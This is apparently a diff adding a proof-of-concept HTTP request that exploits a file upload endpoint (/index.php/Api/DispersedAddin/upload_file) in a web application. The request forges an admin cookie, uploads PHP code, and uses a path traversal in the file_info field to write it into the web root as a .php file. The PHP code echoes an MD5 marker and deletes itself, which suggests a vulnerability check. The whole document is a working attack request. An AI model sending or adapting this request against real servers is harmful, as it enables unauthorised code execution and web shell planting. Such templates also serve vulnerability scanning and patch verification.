@@ -1,0 +1,18 @@
+POST /index.php/Api/DispersedAddin/upload_file HTTP/1.1
+Host: 
+Content-Type: multipart/form-data; boundary=abcdefgh
+Content-Length: 303
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv136.0) Gecko/20100101 Firefox/136.0
+Cookie: account=admin
+Accept-Encoding: gzip
+Connection: close
+
+--abcdefgh
+Content-Disposition: form-data; name="file"; filename="file"
+
+<?php echo md5("DHtGdgEA");unlink(__FILE__);?>
+--abcdefgh
+Content-Disposition: form-data; name="file_info";
+
+[{"file_path": "../../im_webserver/www/eCBCA1c7.php", "file_name": "test.txt", "file_size": "1024"}]
+--abcdefgh--
